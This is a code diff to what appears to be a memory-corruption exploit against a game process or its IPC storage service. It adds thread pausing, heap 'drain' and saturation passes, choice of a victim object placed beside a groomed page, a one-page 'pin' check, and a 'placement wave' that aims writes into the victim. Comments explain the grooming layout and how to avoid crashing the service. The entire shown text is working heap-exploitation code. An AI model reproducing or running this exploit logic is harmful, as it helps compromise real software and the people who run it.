-    if (victim && targeted.ok && targeted.free >= WAVE_FREE_FLOOR_BYTES) {
-        fired = await runPlacementWave({readerSession, packet, arena, block: pageBlock,
-            prepared: wave});
-    } else {
-        if (victim) {
-            note("PIPELINE: free=" + hex(targeted.ok ? targeted.free : 0) +
-                " is under the wave floor " + hex(WAVE_FREE_FLOOR_BYTES) + ", the wave is skipped");
+    if (PAUSE_GAME_THREADS) {
+        const threads = listGameThreads();
+        const selfTid = getCurrentThreadId();
+
+        if (threads) {
+            pausedGame = pauseGameThreads(threads, selfTid);
+            note("pause: threads=" + threads.length +
+                " paused=" + pausedGame.paused.length +
+                " failures=" + pausedGame.failures.length +
+                " self=0x" + selfTid.toString(16));
         } else {
-            note("PIPELINE: no front span was carved, the aim would hit dead space, the wave is skipped");
+            note("pause: the thread list is unavailable, the late phase runs unpaused");
         }
-
-        fired = {last, kick: {ok: false, objects: []}};
     }
 
-    last = fired.last;
+    /*
+     * The pin burst is declared at the pipeline's scope because the cleanup below the try
+     * releases it unconditionally: a const inside the try leaves the cleanup's reference
+     * unbound whenever the try ends before the pin step. releaseBurst accepts null.
+     */
+    let pin = null;
+
+    try {
+        const coarseScheduling = borrowThreadScheduling();
+        const coarseEntries = coarseScheduling ?
+            await coarseDrainLights(arena, readerSession, packet, coarseScheduling,
+                                    MIX_FINE_FLOOR_BYTES) : [];
+
+        for (const light of coarseEntries) {
+            mixLights.push(light);
+        }
+
+        const mixed = saturateSpanClass(readerSession, packet, arena, "6",
+                                        MIX_FINE_FLOOR_BYTES, MIX_FINE_MAX_LIGHTS);
+
+        for (const light of mixed.entries) {
+            mixLights.push(light);
+        }
+
+        if (mixed.anchor) {
+            mixLights.push(mixed.anchor);
+        }
+
+        /*
+         * The boundary goes to the recycle, not the held list: nameVictim closes it and the
+         * victim takes its chunk back. A failed recycle leaves the boundary open, so it joins
+         * the held list for the cleanup instead of leaking.
+         */
+        const named = mixed.boundary ? nameVictim(readerSession, packet, arena, mixed.boundary) : null;
+        const victim = named && named.ok ? named.entry : null;
+
+        if (named && named.ok) {
+            // the boundary was closed by the recycle
+        } else if (mixed.boundary) {
+            mixLights.push(mixed.boundary);
+        }
+
+        if (victim) {
+            targets.push(victim);
+        }
+
+        const targeted = sampleFree(readerSession, packet);
+
+        const drainSummary = "lights=" + mixLights.length +
+            " crossing=" + (mixed.boundary ? "yes" : "none") +
+            " victim=" + (victim ? "open" : "none");
+
+        await step("6 targets", targeted, drainSummary);
+        last = targeted;
+
+        /*
+         * 6b. The fork's pin. One page of class-2 anchors has to cost exactly one page: cheaper
+         * means the slab still had a page's worth of free slots, dearer means the burst carved
+         * more than one page. Either way the reservation is not the single full page the aim
+         * assumes, and this reading says so without needing a hit to prove it.
+         */
+        pin = openBurst(arena, packet, PAGE_OBJECTS);
+        const pinned = sampleFree(readerSession, packet);
+        const pinBytes = targeted.ok && pinned.ok ? targeted.free - pinned.free : null;
+
+        await step("6b pin", pinned, "anchors=" + (pin.ok ? pin.objects.length : 0) +
+            " expected=" + hex(EXPECTED_PAGE_BYTES) +
+            (pinBytes === null ? "" : pinBytes === EXPECTED_PAGE_BYTES ? " exact" : " MISMATCH"));
+
+        last = pinned;
+
+        /*
+         * 5d and 7. The page's own proof and the wave. Closing the 128 chunks returns nothing by
+         * itself, because the slab keeps its pages; the block comes back on the next allocation.
+         * The wave does the release in band, lets the kick return the page, then starts the guard
+         * renames on the hole that leaves. The log line carries both readings.
+         */
+        const pageBlock = children.objects.slice();
+
+        pageBlock.push(synchronizer.objects[ORDER.synchronizerPermanent]);
+
+        /*
+         * The readback set is the victim alone: the first span whose open charged pages is the
+         * block the grooming left at P + 0x1000, so the aim's header lands in it and no other
+         * storage can be reached. The drains sit wherever the game had left their recycled
+         * blocks, far from the landing zone, and the candidate's cache predates the shaping:
+         * neither can ever read anything but "original". The victim is a domain object on its
+         * arena's table, read through that session, not with the session-form ipcStorageRead
+         * that cannot address it.
+         */
+        if (wave) {
+            wave.readbackVictim = victim;
+            wave.readbackDrains = mixLights.length;
+        }
+
+        /*
+         * Without a victim the wave is pointless: the aim would write into free space and every
+         * attempt would read "original" whatever f does. The same skip fires when the drain loop
+         * ate the wave's working room, because a starved sweep crashes the service instead of
+         * measuring anything.
+         */
+        if (victim && targeted.ok && targeted.free >= WAVE_FREE_FLOOR_BYTES) {
+            fired = await runPlacementWave({readerSession, packet, arena, block: pageBlock,
+                prepared: wave});
+        } else {
+            if (victim) {
+                note("PIPELINE: free=" + hex(targeted.ok ? targeted.free : 0) +
+                    " is under the wave floor " + hex(WAVE_FREE_FLOOR_BYTES) + ", the wave is skipped");
+            } else {
+                note("PIPELINE: no front span was carved, the aim would hit dead space, the wave is skipped");
+            }
+
+            fired = {last, kick: {ok: false, objects: []}};
+        }
+
+        last = fired.last;
+    } finally {
+        if (pausedGame && pausedGame.paused.length > 0) {
+            const resumed = resumeGameThreads(pausedGame);
+            note("resume: threads=" + pausedGame.paused.length +
+                " failures=" + resumed.failures.length);
+        }
+    }
 
     note("PIPELINE summary: entry=" + hex(last.free) +
         " targets=" + targets.length + " permanent=" +
